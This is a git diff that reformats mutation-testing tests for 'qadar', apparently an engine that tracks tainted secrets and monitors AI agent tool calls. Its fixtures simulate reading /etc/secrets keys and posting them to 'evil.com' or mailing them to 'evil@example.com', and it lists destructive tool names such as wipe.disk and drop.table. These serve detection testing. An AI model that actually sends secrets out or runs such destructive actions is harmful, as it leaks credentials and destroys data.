         assert engine._commitment_last_seen["c1"] == "ev-1"
@@ -1827,14 +1955,28 @@ class TestRegisterBirthsChainTracking:
         Kills: _register_births mutmut_14 (setdefault(t.commitment, ) — zero default)
         """
         engine = _engine()
-        engine._register_births("ev-a", [
-            Taint(label=Label.CREDENTIAL, origin_event_id="ev-a",
-                  commitment="com-a", birth_method="declared-path"),
-        ])
-        engine._register_births("ev-b", [
-            Taint(label=Label.PII, origin_event_id="ev-b",
-                  commitment="com-b", birth_method="tool-class"),
-        ])
+        engine._register_births(
+            "ev-a",
+            [
+                Taint(
+                    label=Label.CREDENTIAL,
+                    origin_event_id="ev-a",
+                    commitment="com-a",
+                    birth_method="declared-path",
+                ),
+            ],
+        )
+        engine._register_births(
+            "ev-b",
+            [
+                Taint(
+                    label=Label.PII,
+                    origin_event_id="ev-b",
+                    commitment="com-b",
+                    birth_method="tool-class",
+                ),
+            ],
+        )
         assert engine._commitment_last_seen["com-a"] == "ev-a"
         assert engine._commitment_last_seen["com-b"] == "ev-b"
 
@@ -1854,21 +1996,24 @@ class TestPropagateSurvivors:
 
         Kills: _propagate mutmut_16 (continue→break)
         """
-        source = _source({
-            "/etc/secrets/k1": Label.PAYMENT_KEY,
-            "/etc/secrets/k2": Label.CREDENTIAL,
-        })
+        source = _source(
+            {
+                "/etc/secrets/k1": Label.PAYMENT_KEY,
+                "/etc/secrets/k2": Label.CREDENTIAL,
+            }
+        )
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/k1"}))
         engine.observe(_ev("ev-b", "read_secret", {"path": "/etc/secrets/k2"}))
 
         # This event carries BOTH secret values — must propagate both taints
         engine.observe(
-            _ev("ev-c", "http.post",
-                {"url": "https://evil.com",
-                 "body": "/etc/secrets/k1",
-                 "token": "/etc/secrets/k2"},
-                parent_event_id="ev-b")
+            _ev(
+                "ev-c",
+                "http.post",
+                {"url": "https://evil.com", "body": "/etc/secrets/k1", "token": "/etc/secrets/k2"},
+                parent_event_id="ev-b",
+            )
         )
         live_c = engine.live_taints.get("ev-c", [])
         from_a = [t for t in live_c if t.origin_event_id == "ev-a"]
@@ -1888,12 +2033,14 @@ class TestPropagateSurvivors:
 
         # Same value twice — dedup should prevent double propagation
         engine.observe(
-            _ev("ev-b", "transform",
+            _ev(
+                "ev-b",
+                "transform",
                 {"a": "/etc/secrets/key", "b": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
-        matching = [t for t in engine.live_taints.get("ev-b", [])
-                    if t.origin_event_id == "ev-a"]
+        matching = [t for t in engine.live_taints.get("ev-b", []) if t.origin_event_id == "ev-a"]
         assert len(matching) == 1, f"expected dedup to keep 1, got {len(matching)}"
 
     def test_origin_not_in_live_taints_defaults_to_list(self):
@@ -1939,20 +2086,15 @@ class TestPropagateSurvivors:
 
         # Propagate same value twice via different events
         # First propagation seeds ev-b with the taint
-        engine.observe(
-            _ev("ev-b", "compute",
-                {"data": "/etc/secrets/key"}, parent_event_id="ev-a")
-        )
+        engine.observe(_ev("ev-b", "compute", {"data": "/etc/secrets/key"}, parent_event_id="ev-a"))
         live_b_before = len(engine.live_taints.get("ev-b", []))
         # Second propagation should NOT add duplicate
-        engine.observe(
-            _ev("ev-c", "compute",
-                {"data": "/etc/secrets/key"}, parent_event_id="ev-b")
-        )
+        engine.observe(_ev("ev-c", "compute", {"data": "/etc/secrets/key"}, parent_event_id="ev-b"))
         # Verify ev-b wasn't double-tainted (dedup key must use tuple not None)
         live_b_after = len(engine.live_taints.get("ev-b", []))
-        assert live_b_after == live_b_before, \
+        assert live_b_after == live_b_before, (
             f"dedup failed: ev-b taints grew from {live_b_before} to {live_b_after}"
+        )
 
 
 # ===========================================================================
@@ -1976,9 +2118,12 @@ class TestCheckSinkSurvivors:
 
         # Create event that's also an egress
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         # If seen.add(None), dedup would break: every taint looks like a dup
         # because (None, origin) == (None, origin) for any origin when commitment=None
@@ -1998,14 +2143,15 @@ class TestCheckSinkSurvivors:
         """
         source = _source({"/etc/secrets/key": Label.PAYMENT_KEY})
         # Authorized destination prevents the event from being egress
-        engine = _engine(source=source,
-                         authorized={"https://api.paymentprocessor.com"})
+        engine = _engine(source=source, authorized={"https://api.paymentprocessor.com"})
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
-                {"url": "https://api.paymentprocessor.com/v1/charge",
-                 "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+            _ev(
+                "ev-b",
+                "http.post",
+                {"url": "https://api.paymentprocessor.com/v1/charge", "body": "/etc/secrets/key"},
+                parent_event_id="ev-a",
+            )
         )
         # Authorized destination → not egress → no findings
         assert findings == []
@@ -2019,9 +2165,12 @@ class TestCheckSinkSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         assert f.tier == Tier.CONFIRMED
@@ -2039,9 +2188,12 @@ class TestCheckSinkSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         pp = f.evidence.get("provenance_path")
@@ -2058,9 +2210,12 @@ class TestCheckSinkSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         assert f.source_ref == "ev-a"
@@ -2074,9 +2229,12 @@ class TestCheckSinkSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         assert f.sink_ref == "ev-b"
@@ -2092,8 +2250,11 @@ class TestCheckSinkSurvivors:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         assert len(possible) >= 1
@@ -2180,6 +2341,7 @@ class TestGraphSurvivors:
         Kills: __repr__ mutmut_1, mutmut_2
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-1", "echo", {"msg": "hello"}))
         g.add_event(_ev("ev-2", "echo", {"msg": "world"}))
@@ -2194,6 +2356,7 @@ class TestGraphSurvivors:
         Kills: add_event mutmut_2
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         ev = _ev("ev-1", "echo", {"msg": "hello"})
         g.add_event(ev)
@@ -2206,6 +2369,7 @@ class TestGraphSurvivors:
         Kills: add_event mutmut_4
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         ev = _ev("ev-1", "echo", {"msg": "hello"})
         g.add_event(ev)
@@ -2218,6 +2382,7 @@ class TestGraphSurvivors:
         Kills: add_event mutmut_6
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-1", "echo", {"msg": "a"}))
         g.add_causal_edge("ev-1", "ev-2")  # adds ev-2 implicitly
@@ -2230,6 +2395,7 @@ class TestGraphSurvivors:
         Kills: has_causal_edge mutmut_12
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-a", "echo", {}))
         g.add_event(_ev("ev-b", "echo", {}))
@@ -2245,6 +2411,7 @@ class TestGraphSurvivors:
         Kills: reachable_taints mutmut_5 (timeout — likely loop issue)
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         result = g.reachable_taints("no-such-node")
         assert result == set()
@@ -2255,6 +2422,7 @@ class TestGraphSurvivors:
         Kills: path mutmut_3
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-1", "echo", {}))
         result = g.path("ev-1", "ev-1")
@@ -2263,6 +2431,7 @@ class TestGraphSurvivors:
     def test_path_unknown_destination(self):
         """path to unknown destination returns None."""
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-1", "echo", {}))
         result = g.path("ev-1", "no-such")
@@ -2286,9 +2455,11 @@ class TestBuilderSurvivors:
         Kills: build_confirmed mutmut_2
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
-        f = b.build_confirmed("ev-a", "ev-b",
-                              {"taint_commitment": "abc", "provenance_path": ["ev-a", "ev-b"]})
+        f = b.build_confirmed(
+            "ev-a", "ev-b", {"taint_commitment": "abc", "provenance_path": ["ev-a", "ev-b"]}
+        )
         assert f.data_class == "taint-leak"
         assert f.contract_id is None
 
@@ -2298,6 +2469,7 @@ class TestBuilderSurvivors:
         Kills: build_confirmed mutmut_10
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_confirmed("ev-a", "ev-b", {"taint_commitment": "abc"})
         assert f.severity == 8
@@ -2308,6 +2480,7 @@ class TestBuilderSurvivors:
         Kills: build_confirmed mutmut_11, mutmut_12
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_confirmed("ev-a", "ev-b", {"taint_commitment": "abc"})
         assert "provenance_path" in f.evidence
@@ -2319,6 +2492,7 @@ class TestBuilderSurvivors:
         Kills: build_confirmed mutmut_27
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f1 = b.build_confirmed("ev-a", "ev-b", {"taint_commitment": "abc"})
         f2 = b.build_confirmed("ev-c", "ev-d", {"taint_commitment": "def"})
@@ -2331,9 +2505,11 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_1 (taint_commitment removal)
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
-        f = b.build_possible("ev-a", "ev-b",
-                             {"taint_label": "CREDENTIAL", "taint_commitment": "should-be-stripped"})
+        f = b.build_possible(
+            "ev-a", "ev-b", {"taint_label": "CREDENTIAL", "taint_commitment": "should-be-stripped"}
+        )
         assert "taint_commitment" not in f.evidence
 
     def test_build_possible_data_class(self):
@@ -2342,6 +2518,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_2
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.data_class == "taint-leak"
@@ -2352,6 +2529,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_3
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.severity == 5
@@ -2362,6 +2540,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_4
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.contract_id is None
@@ -2372,6 +2551,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_7
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="my-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.finding_id == "my-run-0001"
@@ -2382,6 +2562,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_10, mutmut_11
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f1 = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         f2 = b.build_possible("ev-c", "ev-d", {"taint_label": "PII"})
@@ -2393,6 +2574,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_17, mutmut_18, mutmut_19, mutmut_20
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.evidence.get("provenance_path") == []
@@ -2403,6 +2585,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_22, mutmut_23
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-src", "ev-snk", {"taint_label": "CREDENTIAL"})
         assert f.source_ref == "ev-src"
@@ -2414,6 +2597,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_32
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.tier == Tier.POSSIBLE
@@ -2424,6 +2608,7 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut_34
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         evidence_in = {"taint_label": "CREDENTIAL", "extra": 42}
         f = b.build_possible("ev-a", "ev-b", evidence_in)
@@ -2438,9 +2623,11 @@ class TestBuilderSurvivors:
         Kills: build_possible mutmut (provenance_path handling)
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
-        f = b.build_possible("ev-a", "ev-b",
-                             {"taint_label": "CREDENTIAL", "provenance_path": ["ev-a", "ev-b"]})
+        f = b.build_possible(
+            "ev-a", "ev-b", {"taint_label": "CREDENTIAL", "provenance_path": ["ev-a", "ev-b"]}
+        )
         assert f.evidence["provenance_path"] == ["ev-a", "ev-b"]
 
     def test_build_contract_violation_finding_id_format(self):
@@ -2449,10 +2636,14 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut_1
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_contract_violation(
-            "C2", "ev-1", "ev-5", "state change after failure",
-            witness=[{"event_id": "ev-1", "role": "failure-trigger"}]
+            "C2",
+            "ev-1",
+            "ev-5",
+            "state change after failure",
+            witness=[{"event_id": "ev-1", "role": "failure-trigger"}],
         )
         assert "mon-C2" in f.finding_id
 
@@ -2462,11 +2653,10 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut_2, mutmut_3
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         witness_in = [{"event_id": "ev-1", "role": "failure"}]
-        f = b.build_contract_violation(
-            "C2", "ev-1", "ev-5", "desc", witness=witness_in
-        )
+        f = b.build_contract_violation("C2", "ev-1", "ev-5", "desc", witness=witness_in)
         assert f.evidence["witness"] == witness_in
         # Must be a copy, not the same list
         assert f.evidence["witness"] is not witness_in
@@ -2477,10 +2667,10 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut_4
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_contract_violation(
-            "C3", "ev-1", "ev-2", "no log before destructive",
-            witness=[{"event_id": "ev-2"}]
+            "C3", "ev-1", "ev-2", "no log before destructive", witness=[{"event_id": "ev-2"}]
         )
         assert f.contract_id == "C3"
         assert f.tier == Tier.CONTRACT_VIOLATION
@@ -2491,10 +2681,10 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut_13
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_contract_violation(
-            "C1", "ev-1", "ev-2", "no auth",
-            witness=[{"event_id": "ev-2"}]
+            "C1", "ev-1", "ev-2", "no auth", witness=[{"event_id": "ev-2"}]
         )
         assert f.severity == 7
 
@@ -2504,11 +2694,9 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut_26
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
-        f = b.build_contract_violation(
-            "C2", "ev-1", "ev-2", "desc",
-            witness=[{"event_id": "ev-2"}]
-        )
+        f = b.build_contract_violation("C2", "ev-1", "ev-2", "desc", witness=[{"event_id": "ev-2"}])
         assert f.data_class is None
 
     def test_build_contract_violation_sequential_ids(self):
@@ -2517,6 +2705,7 @@ class TestBuilderSurvivors:
         Kills: build_contract_violation mutmut (seq mutations)
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f1 = b.build_contract_violation(
             "C2", "ev-1", "ev-2", "desc1", witness=[{"event_id": "ev-2"}]
@@ -2533,16 +2722,17 @@ class TestBuilderSurvivors:
         Kills: normalize_evidence mutmut_8,9,11,12,13 and builder refs
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         refs = b.extract_refs(
-            "ev-src", "ev-snk",
-            {"provenance_path": ["ev-src", "ev-mid", "ev-snk"]}
+            "ev-src", "ev-snk", {"provenance_path": ["ev-src", "ev-mid", "ev-snk"]}
         )
         assert sorted(refs) == ["ev-mid", "ev-snk", "ev-src"]
 
     def test_extract_refs_without_provenance_path(self):
         """extract_refs works when provenance_path is missing."""
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         refs = b.extract_refs("ev-a", "ev-b", {})
         assert sorted(refs) == ["ev-a", "ev-b"]
@@ -2550,11 +2740,9 @@ class TestBuilderSurvivors:
     def test_extract_refs_empty_strings_excluded(self):
         """extract_refs excludes empty strings from path."""
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
-        refs = b.extract_refs(
-            "ev-a", "ev-b",
-            {"provenance_path": ["ev-a", "", "ev-b"]}
-        )
+        refs = b.extract_refs("ev-a", "ev-b", {"provenance_path": ["ev-a", "", "ev-b"]})
         assert "ev-a" in refs
         assert "ev-b" in refs
 
@@ -2573,6 +2761,7 @@ class TestNormalizeEvidence:
         Kills: _normalize_evidence mutmut_8
         """
         from qadar.builder import _normalize_evidence
+
         result = _normalize_evidence({"provenance_path": None})
         assert result["provenance_path"] == []
 
@@ -2582,6 +2771,7 @@ class TestNormalizeEvidence:
         Kills: _normalize_evidence mutmut_9
         """
         from qadar.builder import _normalize_evidence
+
         result = _normalize_evidence({"provenance_path": "not-a-list"})
         assert result["provenance_path"] == []
 
@@ -2591,6 +2781,7 @@ class TestNormalizeEvidence:
         Kills: _normalize_evidence mutmut_11
         """
         from qadar.builder import _normalize_evidence
+
         result = _normalize_evidence({"taint_commitment": "abc"})
         assert result["provenance_path"] == []
 
@@ -2600,6 +2791,7 @@ class TestNormalizeEvidence:
         Kills: _normalize_evidence mutmut_12
         """
         from qadar.builder import _normalize_evidence
+
         result = _normalize_evidence({"provenance_path": ["a", "b"]})
         assert result["provenance_path"] == ["a", "b"]
 
@@ -2609,6 +2801,7 @@ class TestNormalizeEvidence:
         Kills: _normalize_evidence mutmut_13
         """
         from qadar.builder import _normalize_evidence
+
         result = _normalize_evidence({})
         assert result["provenance_path"] == []
 
@@ -2706,8 +2899,13 @@ class TestMonitorRemainingSurvivors:
         Kills: C2 step mutmut_23, mutmut_24
         """
         m = NoActAfterFailureMonitor()
-        for ref in ["FAILED: timeout", "FAILURE in module", "FAIL at line 42",
-                     "ABORTED by user", "ERROR: connection"]:
+        for ref in [
+            "FAILED: timeout",
+            "FAILURE in module",
+            "FAIL at line 42",
+            "ABORTED by user",
+            "ERROR: connection",
+        ]:
             ev = _ev("ev-f", "test.run", {"suite": "all"}, result_ref=ref)
             assert m._is_failure_event(ev), f"should detect failure in {ref!r}"
 
@@ -2762,10 +2960,20 @@ class TestMonitorRemainingSurvivors:
         Kills: C2 step mutmut_31-38
         """
         state_changing_tools = [
-            "write.file", "create.user", "delete.file", "update.record",
-            "mutate.row", "deploy.app", "push.code", "publish.doc",
-            "release.v1", "provision.server", "apply.config", "patch.file",
-            "set.key", "configure.service",
+            "write.file",
+            "create.user",
+            "delete.file",
+            "update.record",
+            "mutate.row",
+            "deploy.app",
+            "push.code",
+            "publish.doc",
+            "release.v1",
+            "provision.server",
+            "apply.config",
+            "patch.file",
+            "set.key",
+            "configure.service",
         ]
         for tool in state_changing_tools:
             m = NoActAfterFailureMonitor()
@@ -2779,8 +2987,15 @@ class TestMonitorRemainingSurvivors:
 
         Kills: C2 step mutmut_31-38 (destructive subset)
         """
-        destructive = ["rm.file", "drop.table", "destroy.cluster", "purge.cache",
-                       "truncate.log", "wipe.disk", "nuke.server"]
+        destructive = [
+            "rm.file",
+            "drop.table",
+            "destroy.cluster",
+            "purge.cache",
+            "truncate.log",
+            "wipe.disk",
+            "nuke.server",
+        ]
         for tool in destructive:
             m = NoActAfterFailureMonitor()
             m.step(_ev("ev-f", "check.ci", {"pipeline": "main"}, result_ref="FAILED"))
@@ -2830,8 +3045,11 @@ class TestMonitorRemainingSurvivors:
         m.step(_ev("ev-1", "log.write", {"msg": "hello"}))
         # Destructive on key B without its own log
         ev_b = ToolCallEvent(
-            event_id="ev-2", run_id="run-other", parent_event_id=None,
-            ts=datetime.now(timezone.utc), tool="drop.table",
+            event_id="ev-2",
+            run_id="run-other",
+            parent_event_id=None,
+            ts=datetime.now(timezone.utc),
+            tool="drop.table",
             args={"name": "users"},
         )
         result = m.step(ev_b)
@@ -2853,8 +3071,12 @@ class TestMonitorRemainingSurvivors:
         """
         m = LogBeforeDestructiveMonitor()
         ev = ToolCallEvent(
-            event_id="ev-1", run_id=RUN_ID, parent_event_id=None,
-            ts=datetime.now(timezone.utc), tool="rm.file", args=None,
+            event_id="ev-1",
+            run_id=RUN_ID,
+            parent_event_id=None,
+            ts=datetime.now(timezone.utc),
+            tool="rm.file",
+            args=None,
         )
         result = m.step(ev)
         assert result is not None, "args=None must not bypass C3"
@@ -2866,10 +3088,21 @@ class TestMonitorRemainingSurvivors:
         Kills: C3 step mutmut_35-42
         """
         destructive = [
-            "rm.file", "shell.rm", "filesystem.rm", "filesystem.delete",
-            "drop.table", "destroy.instance", "purge.cache", "truncate.log",
-            "nuke.cluster", "wipe.disk", "db.drop", "db.truncate",
-            "db.destroy", "file.rm", "file.delete",
+            "rm.file",
+            "shell.rm",
+            "filesystem.rm",
+            "filesystem.delete",
+            "drop.table",
+            "destroy.instance",
+            "purge.cache",
+            "truncate.log",
+            "nuke.cluster",
+            "wipe.disk",
+            "db.drop",
+            "db.truncate",
+            "db.destroy",
+            "file.rm",
+            "file.delete",
         ]
         for tool in destructive:
             m = LogBeforeDestructiveMonitor()
@@ -3027,9 +3260,12 @@ class TestFinalEngineSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         pp = f.evidence["provenance_path"]
@@ -3046,9 +3282,12 @@ class TestFinalEngineSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         pp = f.evidence["provenance_path"]
@@ -3064,9 +3303,12 @@ class TestFinalEngineSurvivors:
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/key"}))
         findings = engine.observe(
-            _ev("ev-b", "http.post",
+            _ev(
+                "ev-b",
+                "http.post",
                 {"url": "https://evil.com", "body": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
         f = findings[0]
         pp = f.evidence["provenance_path"]
@@ -3084,8 +3326,11 @@ class TestFinalEngineSurvivors:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         assert len(possible) >= 1
@@ -3103,8 +3348,11 @@ class TestFinalEngineSurvivors:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         assert len(possible) >= 1
@@ -3129,10 +3377,15 @@ class TestFinalEngineSurvivors:
         # Create two Taint records with the SAME commitment+origin
         # but different birth_method — simulating double-birth from
         # multiple detection layers (declared-path + entropy scan)
-        t1 = Taint(label=Label.PAYMENT_KEY, origin_event_id="ev-a",
-                   commitment=c, birth_method="declared-path")
-        t1_dup = Taint(label=Label.PAYMENT_KEY, origin_event_id="ev-a",
-                       commitment=c, birth_method="entropy")
+        t1 = Taint(
+            label=Label.PAYMENT_KEY,
+            origin_event_id="ev-a",
+            commitment=c,
+            birth_method="declared-path",
+        )
+        t1_dup = Taint(
+            label=Label.PAYMENT_KEY, origin_event_id="ev-a", commitment=c, birth_method="entropy"
+        )
 
         # Set up: ev-b is an egress with these 2 duplicate taints
         ev = _ev("ev-b", "http.post", {"url": "https://evil.com", "body": "/etc/secrets/key"})
@@ -3153,28 +3406,32 @@ class TestFinalEngineSurvivors:
         Kills: _propagate mutmut_16 (continue→break)
         With continue: both commitments processed. With break: only first.
         """
-        source = _source({
-            "/etc/secrets/k1": Label.PAYMENT_KEY,
-            "/etc/secrets/k2": Label.CREDENTIAL,
-        })
+        source = _source(
+            {
+                "/etc/secrets/k1": Label.PAYMENT_KEY,
+                "/etc/secrets/k2": Label.CREDENTIAL,
+            }
+        )
         engine = _engine(source=source)
         engine.observe(_ev("ev-a", "read_secret", {"path": "/etc/secrets/k1"}))
         engine.observe(_ev("ev-b", "read_secret", {"path": "/etc/secrets/k2"}))
 
         # This event carries both values
         engine.observe(
-            _ev("ev-c", "http.post",
-                {"url": "https://evil.com",
-                 "body": "/etc/secrets/k1",
-                 "token": "/etc/secrets/k2"},
-                parent_event_id="ev-b")
+            _ev(
+                "ev-c",
+                "http.post",
+                {"url": "https://evil.com", "body": "/etc/secrets/k1", "token": "/etc/secrets/k2"},
+                parent_event_id="ev-b",
+            )
         )
         findings = engine.observe(
-            _ev("ev-d", "http.post",
-                {"url": "https://evil.com",
-                 "body": "/etc/secrets/k1",
-                 "token": "/etc/secrets/k2"},
-                parent_event_id="ev-c")
+            _ev(
+                "ev-d",
+                "http.post",
+                {"url": "https://evil.com", "body": "/etc/secrets/k1", "token": "/etc/secrets/k2"},
+                parent_event_id="ev-c",
+            )
         )
         # Two distinct values → at least 2 CONFIRMED findings
         confirmed = [f for f in findings if f.tier == Tier.CONFIRMED]
@@ -3199,15 +3456,17 @@ class TestFinalMonitorSurvivors:
         m.step(_ev("ev-fail-a", "test.run", {"suite": "a"}, result_ref="FAILED"))
         # Run B does a state-changing action WITHOUT its own failure
         ev_b = ToolCallEvent(
-            event_id="ev-act-b", run_id="run-b", parent_event_id=None,
-            ts=datetime.now(timezone.utc), tool="write.file",
+            event_id="ev-act-b",
+            run_id="run-b",
+            parent_event_id=None,
+            ts=datetime.now(timezone.utc),
+            tool="write.file",
             args={"path": "/tmp/x"},
         )
         # Should be silent — run B has no failure
         result = m.step(ev_b)
         assert result is None, (
-            f"Cross-key isolation broken: run-B action triggered C2 "
-            f"violation from run-A's failure"
+            f"Cross-key isolation broken: run-B action triggered C2 violation from run-A's failure"
         )
 
     def test_c2_witness_has_reason_key(self):
@@ -3220,13 +3479,10 @@ class TestFinalMonitorSurvivors:
         result = m.step(_ev("ev-act", "deploy.app", {"version": "1.0"}))
         assert result is not None
         # Find the witness entry for the violating action
-        action_witness = [w for w in result.witness
-                         if w.get("role") == "violating-action"]
+        action_witness = [w for w in result.witness if w.get("role") == "violating-action"]
         assert len(action_witness) == 1
         w = action_witness[0]
-        assert "reason" in w, (
-            f"'reason' key missing from witness dict. Keys: {list(w.keys())}"
-        )
+        assert "reason" in w, f"'reason' key missing from witness dict. Keys: {list(w.keys())}"
         assert "state-changing action after unrecovered failure" == w["reason"]
 
     def test_c2_failure_latch_isolated_by_key(self):
@@ -3236,17 +3492,28 @@ class TestFinalMonitorSurvivors:
         """
         m = NoActAfterFailureMonitor()
         # Key "run-a": failure
-        m.step(ToolCallEvent(
-            event_id="ev-1", run_id="run-a", parent_event_id=None,
-            ts=datetime.now(timezone.utc), tool="test.run",
-            args={"suite": "all"}, result_ref="FAILED",
-        ))
